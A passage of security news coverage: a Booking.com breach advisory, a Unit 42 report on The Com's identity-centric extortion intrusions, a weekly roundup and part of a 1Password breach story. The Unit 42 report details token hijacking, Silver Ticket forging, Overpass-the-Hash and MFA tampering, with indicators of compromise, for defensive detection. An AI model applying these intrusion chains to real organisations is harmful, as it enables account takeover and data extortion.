+Booking.com hasn’t said when the breach happened, how the attackers got in, or how many people are affected. It also hasn’t said whether the incident affects travelers, accommodation partners, or both.
+
+Booking.com hasn’t named the independent provider, but Tweakers points to AU10TIX, an Israeli identity verification firm that lists Booking.com as a customer. Earlier this month, Saxo Bank reported a data breach involving AU10TIX.
+
+AU10TIX disclosed on December 5 that it found unauthorized access on November 25. An attacker used legitimate verification links issued through one customer’s account, then exploited a vulnerability to access data from “a limited number of other customer organizations.”
+
+Booking.com has not confirmed whether the incidents are connected.
+
+What data may have been stolen
+
+Those potentially affected are customers who went through Booking.com’s identity verification process and whose data the provider held. The company hasn’t published any figures on who’s affected.
+
+The data breach notice lists three categories:
+
+Personal information from identity documents
+
+Images submitted during verification
+
+The results of the verification
+
+AD quotes a Booking.com spokesperson who named ID cards and passports among the potentially exposed data. Hackread also reports passports and national ID cards. A law firm and secondary write-ups also mention selfies. The notice itself says only “images.” Booking.com hasn’t said exactly which document types or personal details may have been exposed.
+
+How to stay safe
+
+Stolen ID data can’t be changed the way a password can, so the main risks are identity fraud and targeted phishing.
+
+Treat unexpected contact with suspicion. Booking.com warns about unsolicited emails, calls, and texts that ask for personal information or bank transfers. Scammers may reference real booking details, so a message that knows your name or trip details isn’t proof it’s genuine.
+
+Verify through official channels. Open the Booking.com app or type the site address yourself. Don’t click links in messages. For stays, contact the property using details from your original confirmation. Following a separate breach at Hostelworld, customers reported receiving phishing messages over WhatsApp that used their real reservation details.
+
+Use unique passwords for every account and turn on multi-factor authentication.
+
+Review statements. Check bank and card statements, email, rewards accounts, and tax documents for anything you don’t recognize.
+
+Consider identity and credit monitoring. It alerts you if your data turns up for sale and helps with recovery. Your own provider may offer it, or you can sign up independently.
+
+If your passport or ID was involved, consider a credit freeze or fraud alert where your country offers them. If you see signs of misuse, report the document to the issuing authority and ask about replacing it.
+
+We have a guide with general advice for those affected by a data breach: Involved in a data breach. Here’s what you need to know.
+
+Author’s note
+
+Given the debate about age restrictions for social media and the age verification these restrictions require, let this be a warning sign. If AU10TIX is indeed the provider involved, it’s not the first time the company has put sensitive personal data at risk. The type of data these providers hold paints a huge bull’s-eye on their backs.
+
+Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance.
+
+### [The Com’s Identity-Centric Extortion Operations Are Using Cloud-Enabled Lateral Movement](https://unit42.paloaltonetworks.com/identity-extortion-cloud-lateral-movement/)
+2026-12-18 · Palo Alto Unit 42 · Palo Alto Networks
+Evidence: first-party · single source · full text
+
+> With ransom demands routinely reaching into the millions, some attackers such as The Com perform extortion-only operations to monetize stolen data without the additional...
+
+Executive Summary
+
+Throughout 2026, Unit 42 researchers tracked a surge in identity-centric extortion operations across six criminal activity clusters affiliated with an online criminal ecosystem known as The Com. These clusters targeted global organizations across various sectors. Here, we examine two real-world intrusion case studies where attackers hijacked legitimate enterprise identities to move laterally across cloud and SaaS environments in order to exfiltrate sensitive data at scale for multimillion-dollar extortion demands. With just one compromised enterprise identity, cybercriminals can leverage trusted permissions and cloud applications to move across corporate environments undetected, blending seamlessly into everyday user behavior.
+
+With ransom demands routinely reaching into the millions, some attackers such as The Com perform extortion-only operations to monetize stolen data without the additional detection risk of deploying ransomware.
+
+In both intrusions we discuss here, control of a legitimate identity enabled the attackers to move laterally across both on-premises systems and cloud resources. In one intrusion, the attackers stole OAuth tokens and hijacked authenticated sessions. The second intrusion involved endpoint-to-cloud lateral movement using authentication data harvested by a malicious browser extension.
+
+Unit 42 tracks this recent surge in identity-centric extortion activity as multiple Com-affiliated criminal activity clusters:
+
+CL-CRI-1116 (BlackFile/Redact)
+
+CL-CRI-1147 (Pink)
+
+CL-CRI-1192 (Helix)
+
+CL-CRI-1182 (Falcon)
+
+CL-CRI-1264 (Vortex)
+
+CL-CRI-1274 (Cinder)
+
+Collectively in 2026, these activity clusters targeted victims across multiple industries, including:
+
+Financial services
+
+Healthcare
+
+High technology
+
+Manufacturing
+
+Professional and legal services
+
+Although these clusters exhibit similar tradecraft and targeting, Unit 42 tracks them separately due to differences in their infrastructure, tooling and operational patterns.
+
+For more details on attribution and victimology, see Unit 42’s detailed report on recent Com-affiliated threat activity, Dialing for Data: Inside the Com’s High-Profile Heists.
+
+Palo Alto Networks customers are better protected from the threats discussed above through the following products and services:
+
+Advanced URL Filtering, Advanced DNS Security and Advanced IP Defense
+
+Cortex XDR and XSIAM
+
+Cortex Cloud
+
+Prisma Browser
+
+Idira Identity and Access Management (IAM)
+
+Idira Privileged Access Management (PAM)
+
+Idira Endpoint Privilege Manager (EPM)
+
+Unit 42 Cloud Security Assessment is an evaluation service that reviews cloud infrastructure to identify misconfigurations and security gaps.
+
+Unit 42 Threat Intel Services are designed to provide organizations with tailored intelligence and direct access to our analysts to help assess relevant threats, prioritize risks and determine appropriate actions.
+
+If you think you might have been compromised or have an urgent matter, contact the Unit 42 Incident Response team.
+
+Related Unit 42 Topics
+
+Extortion, Credential Theft, Cloud
+
+Identity-Centric Extortion Operations
+
+Identity-centric extortion operations are attacks in which criminals exploit identity weaknesses to gain control of legitimate user accounts and then use those accounts to access an organization’s systems and sensitive data and demand payment in exchange for not releasing stolen information. These emerged as a significant threat in 2026. Unit 42 reported that identity weaknesses played a role in 89% of its 2025 incident-response cases, while 65% involved identity-based initial access techniques. Our data for 2026 cases to date shows these trends continuing.
+
+Attackers’ use of compromised identities continued in 2026, alongside an increase in high-volume data extortion operations. Figure 1 summarizes the role of identity and the scale of extortion activity in recent intrusions.
+
+Tracking and Naming Com-Affiliated Groups
+
+Recent observations point to an evolving set of extortion activity clusters linked by common identity-centric tradecraft. We assess that these clusters are affiliated with The Com, a loosely organized online community whose members engage in cybercrime and other illicit activity, including social engineering and extortion. Drawing on the help-desk social engineering and data-extortion tactics used by groups like Bling Libra, Com-affiliated threat activity has evolved from the original CL-CRI-1116 cluster into multiple operational offshoots across 2026.
+
+Google Threat Intelligence Group (GTIG) tracks some Com-affiliated activity as UNC6671.
+
+These clusters operate within the broader “Com” cybercriminal ecosystem. Rather than following a rigid playbook, the attackers draw from a set of common techniques:
+
+Help-desk vishing and IT impersonation
+
+AiTM phishing and SSO/session theft
+
+Multi-factor authentication (MFA) tampering and session persistence
+
+Cloud and SaaS application discovery
+
+Cross-application access and privilege expansion
+
+Automated search, collection and bulk data exfiltration
+
+Financial extortion without data encryption
+
+While specific tools and lures vary across activity clusters, these techniques form the operational backbone of recent Com-affiliated extortion campaigns.
+
+From Identity Compromise to Cloud Expansion
+
+The following case studies examine two intrusions involving identity-centric extortion actors, with particular focus on lateral movement into and across cloud and SaaS environments. Although the incidents differed in their initial access and execution paths, both show how attackers can use a legitimate user’s account access to move beyond the originally compromised system. We explain how the attackers used valid credentials, stolen authentication tokens and cloud permissions to move laterally and reach additional systems and data stores.
+
+Case 1: Misusing Administrative Roles for Cloud-Native Lateral Movement
+
+In early 2026, Unit 42 researchers reviewed an intrusion at a multinational infrastructure services organization attributed with moderate confidence to CL-CRI-1116 (BlackFile). The attackers targeted several users, including a high-level executive, referred to here as User 1, and later an external contractor account that we refer to as User 2. The goal of the attack was to reach sensitive data that was accessible through the organization’s primary cloud-based enterprise content repository. After initial access and identity compromise, the intrusion progressed over several weeks along two parallel paths:
+
+An on-premises vector targeting Active Directory
+
+A cloud vector targeting the organization’s Microsoft 365 cloud tenant
+
+Figure 2 illustrates these two paths.
+
+On-Premises Expansion
+
+The attackers established initial access by targeting employees with passkey-themed phishing lures and adversary-in-the-middle (AiTM) proxies, resulting in OAuth token theft and session hijacking. By capturing active session tokens, the attackers were able to impersonate authorized employees and connect directly to corporate cloud services, bypassing login screens and multi-factor authentication. This granted the attackers access to several legitimate user accounts, including that of a targeted high-value user (User 1).
+
+About three weeks after the initial token theft and session hijacking, the attackers forged a Kerberos Silver Ticket. This ticket enabled them to gain access to and escalate privileges on a contractor-assigned workstation. Using the host’s stolen computer account key, the attackers created a counterfeit Ticket Granting Service (TGS) ticket (a Silver Ticket) that impersonated an external contractor account (User 2).
+
+The attackers added administrative Security Identifiers (SIDs) to the ticket’s Privilege Attribute Certificate (PAC), allowing the forged ticket to grant elevated access to services on the contractor-assigned workstation without requesting a TGS from the domain controller. The attackers subsequently used this access to unlock targeted Active Directory user accounts.
+
+A week after the Silver Ticket event, the attackers executed an Overpass-the-Hash technique against a primary domain controller, requesting a Kerberos Ticket Granting Ticket (TGT) with an acquired NTLM hash to authenticate as the compromised user and access Kerberos-protected domain resources.
+
+Two weeks later, the attackers attempted to further broaden their access through spearphishing. Operating from User 1’s compromised corporate mailbox, the attackers sent malicious phishing emails to additional targets across the organization.
+
+Case 1 Cloud Lateral Movement
+
+Concurrently, the attackers pivoted into the organization’s Microsoft 365 cloud tenant. Operating from remote infrastructure consisting mainly of IP addresses 179.43.185[.]226 and 72.128.36[.]36, the attackers used User 2’s valid cloud credentials to access administrative cloud APIs. The attackers automated API access using the python-requests HTTP client and routed traffic through proxy IP address 213.210.58[.]97 to register attacker-controlled Microsoft Authenticator devices.
+
+Using User 2’s administrative access, the attackers then manipulated cloud roles, assigning Site Collection Administrator privileges over User 1’s OneDrive and SharePoint content to User 2’s synchronized cloud identity. This privilege grant enabled cloud-native lateral movement across user storage boundaries, allowing the attackers to bypass User 1’s endpoint and directly access User 1’s private cloud files using User 2’s cloud identity. This movement did not stem from a Microsoft platform flaw or vulnerability, but from the misuse of native administrative features using compromised credentials.
+
+Case 2: Malicious Browser Extension Enables Endpoint-to-Cloud Lateral Movement
+
+In mid-2026, Unit 42 researchers examined an intrusion attributed with high confidence to CL-CRI-1192 (Helix) at a North American healthcare organization. After initial access, the attackers used a malicious browser extension to access credentials, with the end goal of reaching data in the organization’s cloud-based enterprise content repository. The attackers used the authentication data harvested from the compromised endpoints to attempt to move laterally into the organization’s cloud environment from remote infrastructure.
+
+Case 2 Cloud Lateral Movement
+
+The intrusion was discovered on User A’s workstation, which we refer to as Endpoint A. We assess that the attackers used a maliciously configured RMM tool on Endpoint A to access the host, and to sideload a Chromium extension designed to harvest enterprise credentials, browser cookies and session tokens.
+
+Several days later, the attackers initiated lateral movement. Using User A’s stolen credentials, the attackers used Kerberos to authenticate to another workstation, which we call Endpoint B. The interactive user session that the attackers established was consistent with Remote Desktop Protocol (RDP) access. Endpoint B was assigned to a different user, highlighting unauthorized cross-host access.
+
+Approximately 11 minutes after the attackers authenticated to Endpoint B using User A’s compromised credentials, endpoint telemetry captured Microsoft Edge writing a ZIP archive containing the malicious browser extension to User A’s Downloads directory. The browser process originated from Edge’s per-user configuration process during Windows Active Setup. Although the browser initially launched in background mode, the evidence suggests that the attackers subsequently used the existing browser process to download the archive.
+
+Unlike on Endpoint A, we observed no RMM tool activity on Endpoint B. We also found no SMB traffic, RPC connections or administrative share access that would indicate a local archive transfer. The file creation and associated browser quarantine activity instead indicated that the attackers downloaded the archive through Edge before accessing and likely extracting its contents through Windows Explorer. The attack flow is illustrated in Figure 3.
+
+As Figure 4 shows, endpoint detection telemetry captured Windows Explorer accessing the ZIP archive and interacting with its associated Windows Recent Items shortcut. Shortly afterward, Edge established an outbound HTTPS connection to itkeyhelp[.]com, followed approximately 10 seconds later by an alert indicating that msedge.exe loaded the malicious browser extension. The sequence of events is consistent with manual download, extraction and deployment of the extension on Endpoint B.
+
+Later the same day, the attackers used cloud session tokens that were hijacked via the malicious extension to attempt authentication into the organization’s Microsoft 365 cloud tenant from remote infrastructure. The authentication attempts originated from commercial VPN infrastructure with source IP addresses in the U.S. and Canada, consistent with the geographic region of the targeted organization. Attackers may use VPN infrastructure within the same geographic region in an attempt to evade location-based cloud access restrictions or reduce geographic anomalies that can lead to unauthorized authentication or "impossible travel" alerts.
+
+This intrusion illustrates how attackers can attempt endpoint-to-cloud lateral movement using harvested authentication data, extending their operations beyond the compromised endpoints without requiring continued access to the local environment. The malicious browser extension facilitated credential and token theft. The subsequent use of stolen session tokens targeted cloud resources. Organizations can reduce exposure to these techniques by enforcing browser extension allowlists, restricting unauthorized extension installations and implementing controls that detect and prevent the reuse of stolen authentication tokens.
+
+The Contextual Key to Identifying Identity Attacks
+
+Once an attacker holds a valid identity, most of the actions in their attack flow look like normal work. They sign in with a legitimate account and use tools and resources provided by the organization. Attackers use commercial VPNs and proxies to make the traffic look like ordinary connections. Even registering new MFA methods or running a compliance search can appear as routine admin tasks, and bulk data access can look like the behavior of a busy user.
+
+What exposes the attackers is context. A sign-in, a file read or an MFA change becomes suspicious when it is compared with that identity’s own history and with the rest of the tenant, and when the network from which the activity originated is identified as unusual or suspicious.
+
+Suspicious Identity Activities
+
+The intrusion in Case 1 shows how behavioral and network context expose attacker activity in practice.
+
+Anonymized and Unusual Sign-Ins
+
+The attackers never signed in from their own network. Every session went through commercial VPNs, residential proxies or rented servers. Employees do sometimes use a VPN, but a corporate account signing in through an anonymizing service that the organization doesn’t use is a strong sign that someone is obfuscating their true geographical location and source infrastructure. The same sessions often came from countries and network providers the user had never signed in from before. Some came from automated HTTP clients, where the user normally signed in through a browser.
+
+How to defend: Defenders can enrich sign-in logs with IP intelligence to identify commercial VPNs, residential proxies and hosting providers. This enrichment enables layered detection rules:
+
+Anonymizing infrastructure: Flag successful sign-ins originating from anonymizing services, especially services that are rarely or never seen in the environment.
+
+Historical baseline anomalies: Compare each sign-in with the user’s own history to detect unfamiliar countries, autonomous system numbers (ASNs) and user agents.
+
+MFA Persistence
+
+The attacker’s next move showed the importance of those sign-ins. Minutes after signing in to a compromised account from a country new to that user, the attackers registered a Microsoft Authenticator app on it. Registering a new MFA method is normal user behavior. Registering a new MFA method right after an initial sign-in from an anomalous country is how attackers maintain access after password resets. Shortly after the sign-in, the same IP address tried the same registration on a second account. One IP address setting up MFA for two unrelated employees points to a single, malicious operator, not to two users fixing their phones.
+
+How to defend: Defenders can monitor the network context and tenant-wide patterns of each new MFA registration.
+
+The first signal flags registrations originating from one of the following:
+
+A country new to the user or the organization
+
+An ASN never seen in the organization
+
+An unfamiliar user agent
+
+Comparing the registration with the rest of the tenant adds a second signal that has two aspects:
+
+Flagging any method that few or no other accounts have registered recently
+
+Flagging any account that sets up an additional MFA registration method within 30 days of an existing method
+
+Bulk Collection
+
+The attackers attempted data exfiltration using a python-requests script that reads a large amount of one user’s SharePoint and OneDrive content. Each FileAccessed event looked routine, but the account was suddenly opening far more files than usual. Most of them were files the user had never touched, and the account was using a scripting client instead of the user’s normal browser or Office apps. Those signs indicate a script copying a mailbox and file store, not the usual actions of a person at work.
+
+How to defend: Defenders can monitor for anomalous spikes in SaaS file access by comparing a user’s activity against their established behavioral baseline. Figure 5 demonstrates this detection rule in Cortex XSIAM.
+
+None of these events are inherently malicious on their own. They become suspicious when compared with activities that are considered normal for the identity and the organization.
+
+Conclusion
+
+Com-affiliated criminal activity clusters are increasingly performing identity-centric extortion attacks. Once an initial foothold is established, identity itself becomes the primary mechanism for expanding access across an environment. Our analysis of two case studies shows how compromised identities can enable lateral movement from endpoints into cloud environments and across cloud applications, users and data stores without relying exclusively on traditional host-to-host techniques.
+
+While threat actors within The Com ecosystem frequently shift their branding and infrastructure, their continued reliance on trusted identities, cloud services and SaaS applications presents a persistent challenge for defenders.
+
+Defenders should continue to monitor for new activity associated with these clusters, while also hunting for the behaviors that persist across individual operations. Identity telemetry, cloud audit logs and SaaS activity should be analyzed together wherever possible, to identify lateral movement before it leads to further compromise or large-scale data theft.
+
+Palo Alto Networks Protection and Mitigation
+
+How Cortex Detects the Threat Actor
+
+Cortex builds a view of normal behavior by profiling each identity and the tenant as a whole. For every user, Cortex learns:
+
+The countries, ASNs and user agents that the user signs in from
+
+Whether the user has added MFA methods recently
+
+How many files the user usually accesses
+
+Across the tenant, Cortex learns which tunnel operators, countries and MFA methods are common. Cortex also enriches every sign-in IP address with Spur data, so that traffic from anonymizing VPNs and proxies is labeled for what it is, instead of looking like a home or office connection.
+
+Detections compare each new event with those profiles:
+
+“Successful SSO authentication from a suspicious tunnel operator” raises sign-ins through Spur-flagged tunnels.
+
+“A user connected from a new country” and “First SSO access from ASN for user” flag sign-ins from locations and networks outside the user’s history.
+
+“Suspicious authentication method addition to Azure account” checks each new MFA registration against the user’s profile.
+
+“Massive files access in Microsoft SharePoint or OneDrive” rule compares a user’s file activity with their own established behavioral baseline.
+
+Relevant Palo Alto Networks Products and Services
+
+Palo Alto Networks customers are better protected from the threats discussed above through the following products and services:
+
+Advanced URL Filtering, Advanced DNS Security and Advanced IP Defense identify known domains and URLs associated with this activity as malicious.
+
+Cortex XDR and XSIAM are designed to detect the identity-based threats described in this article through User and Entity Behavior Analytics (UEBA) and Identity Threat Detection and Response (ITDR). Cortex builds behavioral profiles of each identity over time with machine learning, analyzing activity from endpoints, identity providers and cloud applications.
+
+Cortex Cloud can help protect cloud posture and runtime operations against identity-driven threats by pairing static permission baselines with deep behavioral context. By embedding the functional identity baselines discussed in this research into our detection engine, for both cloud VM compute and serverless agents, Cortex Cloud adds a vital layer of operational context. Enabling security teams to filter out noisy false positives and decisively catch threat actors attempting to disguise their activity, alter configurations or execute anomalous operations in the environment.
+
+Prisma Browser is designed to mitigate the browser-based initial access and credential-harvesting vectors observed in this research. It can help detect and block access to AiTM-proxied pages impersonating known services’ login pages, as well as phishing sites reached via links in phishing emails regardless of the email’s source. To counter extension-based attacks, Prisma Browser can also help detect malicious extensions, prevent their installation, and remove already installed extensions regardless of how they are deployed, covering both user-installed and sideloaded extensions.
+
+Idira Identity and Access Management (IAM) is designed to enable secure, unified access across human, machine and AI identities, balancing granular control with a seamless user experience. Powered by SSO, phishing-resistant MFA, passwordless login and enterprise password management, Idira IAM can help extend intelligent privilege controls and session security across the broader workforce.
+
+Idira Privileged Access Management (PAM) is designed to unify privileged access across human, machine and agentic identities to secure cloud access across multi-cloud environments. Building on proven PAM, it can help deliver centralized secrets management alongside modern controls like just-in-time access and zero standing privileges.
+
+Idira Endpoint Privilege Manager (EPM) is designed to enable enterprises to reduce risk, satisfy compliance and streamline operations. It can help implement least privilege via policy-driven elevation and removal of standing admin rights, and blocks risky actions such as executing unvetted applications and access to memory of other processes, while providing audit-ready evidence and unified identity governance.
+
+Unit 42 Cloud Security Assessment is an evaluation service that reviews cloud infrastructure to identify misconfigurations and security gaps.
+
+Unit 42 Threat Intel Services are designed to provide organizations with tailored intelligence and direct access to our analysts to help assess relevant threats, prioritize risks and determine appropriate actions.
+
+If you think you may have been compromised or have an urgent matter, get in touch with the Unit 42 Incident Response team or call:
+
+North America: Toll Free: +1 (866) 486-4842 (866.4.UNIT42)
+
+UK: +44.20.3743.3660
+
+Europe and Middle East: +31.20.299.3130
+
+Asia: +65.6983.8730
+
+Japan: +81.50.1790.0200
+
+Australia: +61.2.4062.7950
+
+India: 000 800 050 45107
+
+South Korea: +82.080.467.8774
+
+Palo Alto Networks has shared these findings with our fellow Cyber Threat Alliance (CTA) members. CTA members use this intelligence to rapidly deploy protections to their customers and to systematically disrupt malicious cyber actors. Learn more about the Cyber Threat Alliance.
+
+Indicators of Compromise
+
+CL-CRI-1116 Case Study
+
+IP Addresses
+
+179.43.185[.]226 – executed API requests via python-requests/2.28.1
+
+72.128.36[.]36 – observed attacker egress IP in compliance search targeting User 1
+
+213.210.58[.]97 – proxy IP used to register malicious apps and modify MFA
+
+User-Agent String Observed During Exfiltration
+
+python-requests/2.28.1
+
+CL-CRI-1192 Case Study
+
+C2 Domain
+
+itkeyhelp[.]com
+
+MITRE ATT&CK Techniques
+
+Table 1 summarizes selected techniques from the case studies and their corresponding MITRE ATT&CK mappings.
+
+MITRE ATT&CK Tactic
+
+Threat Actor Action
+
+MITRE ATT&CK Technique Mapping
+
+Initial Access/ Defense Evasion
+
+Authenticated using stolen credentials and hijacked OAuth session tokens.
+
+T1078: Valid Accounts
+
+Lateral Movement
+
+Used stolen authentication material to access enterprise cloud resources from remote infrastructure.
+
+T1550.001: Application Access Token, T1550.004: Web Session Cookie
+
+Privilege Escalation/ Credential Access
+
+Forged Kerberos TGS tickets with injected administrative SIDs.
+
+T1558.002: Silver Ticket
+
+Lateral Movement/ Defense Evasion
+
+Requested a Kerberos TGT from the domain controller using an acquired NTLM hash.
+
+T1550.002: Pass the Hash
+
+Lateral Movement
+
+Sent phishing lures from a compromised internal mailbox to colleagues.
+
+T1534: Internal Spearphishing
+
+Defense Evasion/ Initial Access
+
+Accessed Microsoft 365 APIs using valid cloud accounts.
+
+T1078.004: Cloud Accounts
+
+Persistence/ Defense Evasion
+
+Registered unauthorized Microsoft Authenticator devices on compromised accounts.
+
+T1556.006: Multi-Factor Authentication
+
+Persistence/ Privilege Escalation
+
+Assigned an external identity as Site Collection Administrator over private repositories.
+
+T1098.003: Additional Cloud Roles
+
+Table 1. Major MITRE ATT&CK techniques used by the attackers.
+
+Additional Resources
+
+UNC6671 Rebrands: Multi-Brand Vishing Extortion Targets Financial Services and Enterprise Cloud Environments – Google Threat Intelligence Group
+
+2026 Unit 42 Global Incident Response Report - Palo Alto Networks – Unit 42, Palo Alto Networks
+
+2026-03-12 (THURSDAY): Vishing Campaigns Lead to Data Theft and Extortion – Unit 42, Palo Alto Networks
+
+2026-06-03 (WEDNESDAY): PINK EXTORTION BRAND ACTIVITY (CL-CRI-1147) – Unit 42, Palo Alto Networks
+
+2026-07-15 (WEDNESDAY): CL-CRI-1182 ACTIVITY (ASSOCIATED WITH "FALCON" GROUP) – Unit 42, Palo Alto Networks
+
+2026-08-27 (THURSDAY): New Passkey-Themed Subdomains Target Numerous Industries – Unit 42, Palo Alto Networks
+
+Bling Libra Archives – Unit 42, Palo Alto Networks
+
+Dialing for Data: Inside The Com’s High-Profile Heists – Unit 42, Palo Alto Networks
+
+Out of the Crypt: The Evolving Cyber Extortion Economy – Unit 42, Palo Alto Networks
+
+### [In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft](https://www.securityweek.com/in-other-news-deloitte-breach-affects-390k-googles-gemini-titanium-record-crypto-theft/)
+2026-12-18 · SecurityWeek · Deloitte
+Evidence: press · single source · full text
+
+> Google joins frontier cyber model race with Gemini Titanium Google has launched Gemini Titanium, a frontier AI model built for cyber defense work that ranges from vulnerability...
+
+Not every important security story gets its own article. SecurityWeek’s weekly cybersecurity news roundup fills that gap with brief summaries of developments that are still relevant to defenders.
+
+This week’s edition covers data breaches, emerging malware, AI research, vulnerabilities, and other notable events, helping readers keep track of a fast-moving cybersecurity landscape.
+
+Here are this week’s highlights:
+
+Deloitte breach affects nearly 390,000
+
+Breach notification data shows that nearly 390,000 people were affected by the breach of Deloitte’s employee payroll records, which the company detected on September 21. The compromised information may include names, dates of birth, SSNs, and financial account details.
+
+Advertisement. Scroll to continue reading.
+
+Bugs from Italian AI hacking alert land in CISA KEV
+
+CISA’s latest KEV update appears to draw heavily on a November alert from CSIRT Italia about AI agents being used to hack large numbers of systems within hours. Of the 22 flaws added on December 16, 15 are on the Italian agency’s list of vulnerabilities exploited in those campaigns. Affected products include F5 BIG-IP, Veeam Service Provider Console, Grafana, Next.js and Apache Tomcat (some of the bugs were patched years ago), but neither agency has said how the individual flaws were used.
+
+OpenAI tests exploits that think on their feet
+
+OpenAI has described a technique in which an AI model steers an exploit as it runs, deciding what to do next based on what it reads from the target’s memory. In the company’s own tests on a heavily loaded server, GPT-6 Cyber achieved code execution in every run using a known NGINX vulnerability (CVE-2026-123007), while a hardcoded exploit stopped each time. The company says some flaws considered too difficult to exploit may now be reliably exploitable, and it’s urging defenders to add AI-assisted testing to their triage process.
+
+Malicious apps root Android phones and target iPhone wallets
+
+ESET has analyzed two new mobile malware families distributed through AuroraEx, a fake crypto investment platform it believes is a pig butchering scam. GhostBroker exploits two Linux kernel flaws to gain temporary root access on Android devices, then streams the screen and gives attackers remote control. DarkSwordBroker poses as an iOS VPN app and relies on exploits, including one tied to the DarkSword exploit chain, to grab keychain data and the contents of more than 150 crypto wallet apps.
+
+Fake think tank and news pages lure foreign policy experts
+
+Iru has detailed an Iran-linked cyberespionage campaign that targets US foreign policy experts with fake Atlantic Council meeting and CBS News guest invitation pages. The fake Atlantic Council portal uses a ClickFix-style trick to get visitors to paste a command that installs a backdoor on Macs, while Windows users are served a separate backdoor. Iru hasn’t identified any victims so far.
+
+Cloud hacking contest pays out $810,000 for 12 zero-days
+
+Researchers earned $810,000 for 12 zero-day vulnerabilities demonstrated at ZeroDay.Cloud, the hacking competition Wiz held at Black Hat Europe with AWS, Google Cloud and Microsoft. Idan Avishai won the title and $300,000 for a gVisor container escape and a pre-authentication remote code execution flaw in PostgreSQL. Other successful exploits targeted Envoy, Nvidia Container Toolkit, LiteLLM, the Linux kernel, Containerd and Docker.
+
+Barnes & Noble security incident
+
+Barnes & Noble has taken its Barnes & Noble Press self-publishing site offline as a precaution after a cyberattack at partner systems the platform depends on. The company says authors’ account and payment data were not compromised and book sales will continue, but authors can’t access their vendor accounts or upload and edit projects.
+
+NemesIIS flaw targeted by worm
+
+ESET has found a worm, called NemesIIS Autohunt by its creators, that scans for internet-facing Microsoft IIS and ASP.NET servers and exploits the NemesIIS vulnerability (CVE-2026-142748). The worm can attack targets its operators choose or pick its own, favoring a list of 34 countries, and its Simplified Chinese status messages suggest a Chinese-speaking author. ESET has also seen three China-aligned APT groups trying to exploit the vulnerability.
+
+Record year for crypto theft
+
+Hackers have stolen nearly $9 billion in cryptocurrency this year, more than three times the 2025 total, and the number of hacks has nearly tripled, according to TRM Labs. The October theft of $6.36 billion from Binance, which TRM attributes to North Korea, accounts for about 70% of the losses, and North Korea’s share of stolen funds has risen to 83%. TRM says AI may help explain a surge in small code exploits, but it can’t yet measure how much AI contributed.
+
+3 Venezuelans jailed for ATM jackpotting
+
+Three Venezuelan men have been sentenced in the US to between one year and 13 months in prison for trying to jackpot ATMs at Crane Federal Credit Union branches in Indiana. In October 2025 they used a master key to open three ATMs and tamper with their hard drives, but the scheme failed and they got no cash. They will be deported after serving their sentences.
+
+Broadcom warns of critical Kubernetes flaw in VMware products
+
+Broadcom has warned that a critical Kubernetes vulnerability (CVE-2026-126533) affects VMware vSphere Supervisor, Data Services Manager, Telco Cloud Platform and vSphere Kubernetes releases. An attacker who can create or modify objects in an affected cluster could use it to gain cluster-wide access. VMware patches are still pending, but workarounds are available.
+
+Google joins frontier cyber model race with Gemini Titanium
+
+Google has launched Gemini Titanium, a frontier AI model built for cyber defense work that ranges from vulnerability discovery and exploitation to malware reverse engineering and AI red teaming. Access is limited to approved partners through Fairwind Beacon, a new tier of its Fairwind Program with tighter vetting. Google says the model found five times more verified Chromium vulnerabilities than rival models, including 140 previously unknown ones. In addition, five researchers and research groups given 48 hours of early access reported more than 100 zero-days in critical systems.
+
+### [In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft](https://news.google.com/rss/articles/CBMitwFBVV95cUxQTWxuYWRUR1dvRGh5cEpWSHctNlhiODdHak5tdG5XLVBDZFBEa2Q1VWtyNGI3QVR1T05oUmstN0ZUM1puXzEzazNmWS1QYW5ldXduTkY2NGc0c0ppMDJOM0ZzaERXMm0yTFlsR2haMHRfNFREeTBLbFRQTzVzWnZZMHp6T28zdXNXS3JfTGVzcnFXWUpyd05BbV84eDJsS1p3TktUdEN3QTdua0lWV1NTQ1hFNGpQWnPSAbwBQVVfeXFMTjBBa2s0cFlwTXRWTmVSUG8tOXRTWkV1dDJMRmY4Y1hZOHdqejl4X1FaQXFCZlBjZU1FVllRTlJ2aHJPRHdRTE1VVWJITTRLRGE3MDBrUFFkNlJzVEI0YS1EWnFrWHZOalBsV3RxNFEzZ2I4enpGc3BmcDQ3VWp0cTFPWGllMktSb1gtUzZmR0pTVDRjWXhWSG91dndJUksxa2x0OHZpcU9XTGNvc1pBVW41WHBKXzlUbDJpWmw?oc=5)
+2026-12-18 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
+
+### [Fake Job Interview Led to 1Password Data Breach](https://www.securityweek.com/fake-job-interview-led-to-1password-data-breach/)
+2026-12-18 · SecurityWeek · 1Password
+Evidence: press · 3 sources · full text
+
+> The incident occurred between November 17 and November 19, when a threat actor downloaded 1Password source code and customer data and pushed malicious code to a backend service
+
+A fake job interview led to the compromise of customer data in November, the password management and identity protection company 1Password has revealed.
+
+The incident occurred between November 17 and November 19, when a threat actor downloaded 1Password source code and customer data and pushed malicious code to a backend service.
+
+It all started in early November, when the threat actor approached a 1Password developer with a fake job offer at a large European fintech organization, the company says in a technical report.
+
+The developer agreed to participate in a live coding challenge and, on November 14, downloaded a repository on a personal device to complete the exercise. The download contained malicious code.
+
+This allowed the threat actor to use an established SSH connection to pivot to the developer’s 1Password Linux device and steal their GitHub CLI OAuth token for the company’s internal GitHub environment.
+
+On November 17, the attacker used the stolen token to access 1Password’s GitHub organization, verify permissions, and download certain repositories.
+
+Advertisement. Scroll to continue reading.
+
+On November 19, the threat actor returned and cloned more repositories. They also pushed malicious code and tagged it as a release, triggering release automation that deployed the backend service to production, 1Password explains.
+
+The hackers also used an AWS service account access key hard-coded in one of the stolen repositories that allowed them to list file names on a non-production bucket.
+
+According to 1Password, on November 19, the threat actor built a list of repositories to target, then deployed their own workflow to exfiltrate secrets in an encoded form, so they would not be flagged by GitHub.
+
+Next, the threat actor used the stolen secrets to expand their access, and used GitHub App private keys that provided them with write access to code and releases.
+
+“The threat actor pushed malicious code and was able to tag the code as a release, which triggered the release automation, deploying the backend service to production. […] The threat actor used the compromised backend service to download a subset of rows from two database tables,” 1Password says.
+
+The attack staged the rows harvested from the users and file_references database tables as files in the customer file-attachments bucket, generated 24-hour TTL download links, and fetched the files via the CDN in front of the bucket, but never accessed the bucket directly.
+
+Suspected AI-assisted attack
+
